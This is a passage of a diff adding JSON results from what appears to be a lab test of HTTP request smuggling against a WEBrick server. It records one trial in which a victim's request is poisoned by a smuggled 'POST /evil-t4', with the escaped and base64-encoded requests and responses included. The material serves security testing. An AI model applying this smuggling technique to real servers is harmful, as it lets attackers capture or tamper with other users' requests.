+        "backend_peer_port_same": true,
+        "cross_user_effect": true,
+        "separate_frontend_connections": true,
+        "victim_clean": false,
+        "victim_poisoned": true
+      },
+      "expectation_met": true,
+      "expected_inputs": {
+        "forwarded_victim_request_escaped": "GET /victim-t4 HTTP/1.1\r\nhost: lab\r\n\r\n",
+        "forwarded_victim_request_len": 38,
+        "smuggled_headers_len": 57
+      },
+      "trial": "t4",
+      "victim": {
+        "closed": false,
+        "elapsed_ms": 43.817,
+        "local_port": 58738,
+        "request_b64": "R0VUIC92aWN0aW0tdDQgSFRUUC8xLjENCmhvc3Q6IGxhYg0KY29ubmVjdGlvbjogY2xvc2UNCg0K",
+        "request_escaped": "GET /victim-t4 HTTP/1.1\r\nhost: lab\r\nconnection: close\r\n\r\n",
+        "request_len": 57,
+        "request_sha256": "1f7a4a8ce6744c1be46dc3669fa86c635b36f00dd4ed168f02bace484b401198",
+        "response": {
+          "body_text": "{\"headers\":[[\"aG9zdA==\",\"bGFi\"],[\"Y29udGVudC1sZW5ndGg=\",\"Mzg=\"]],\"method\":\"UE9TVA==\",\"version\":\"MS4x\",\"uri\":\"L2V2aWwtdDQ=\",\"body\":\"R0VUIC92aWN0aW0tdDQgSFRUUC8xLjENCmhvc3Q6IGxhYg0KDQo=\",\"peer_addr\":\"192.168.128.4\",\"peer_port\":49970}",
+          "echo": {
+            "body": "GET /victim-t4 HTTP/1.1\r\nhost: lab\r\n\r\n",
+            "headers": [
+              [
+                "host",
+                "lab"
+              ],
+              [
+                "content-length",
+                "38"
+              ]
+            ],
+            "method": "POST",
+            "peer_addr": "192.168.128.4",
+            "peer_port": 49970,
+            "uri": "/evil-t4",
+            "version": "1.1"
+          },
+          "headers": {
+            "connection": [
+              "close"
+            ],
+            "content-length": [
+              "231"
+            ],
+            "date": [
+              "Mon, 14 Dec 2026 20:32:08 GMT"
+            ],
+            "server": [
+              "WEBrick/1.8.1 (Ruby/3.3.14/2026-11-19)"
+            ]
+          },
+          "status": 200,
+          "status_line": "HTTP/1.1 200 OK"
+        },
+        "response_b64": "SFRUUC8xLjEgMjAwIE9LDQpzZXJ2ZXI6IFdFQnJpY2svMS44LjEgKFJ1YnkvMy4zLjE0LzIwMjYtMTEtMTkpDQpkYXRlOiBNb24sIDE0IERlYyAyMDI2IDIwOjMyOjA4IEdNVA0KY29udGVudC1sZW5ndGg6IDIzMQ0KY29ubmVjdGlvbjogY2xvc2UNCg0KeyJoZWFkZXJzIjpbWyJhRzl6ZEE9PSIsImJHRmkiXSxbIlkyOXVkR1Z1ZEMxc1pXNW5kR2c9IiwiTXpnPSJdXSwibWV0aG9kIjoiVUU5VFZBPT0iLCJ2ZXJzaW9uIjoiTVM0eCIsInVyaSI6IkwyVjJhV3d0ZERRPSIsImJvZHkiOiJSMFZVSUM5MmFXTjBhVzB0ZERRZ1NGUlVVQzh4TGpFTkNtaHZjM1E2SUd4aFlnMEtEUW89IiwicGVlcl9hZGRyIjoiMTkyLjE2OC4xMjguNCIsInBlZXJfcG9ydCI6NDk5NzB9",
+        "response_len": 375,
+        "response_sha256": "0e2e340ae6d055641f881e15d5d9834e0cf86b1ad47c5cb8889f61121d8233dd"
+      }
+    }
+  ]
+}
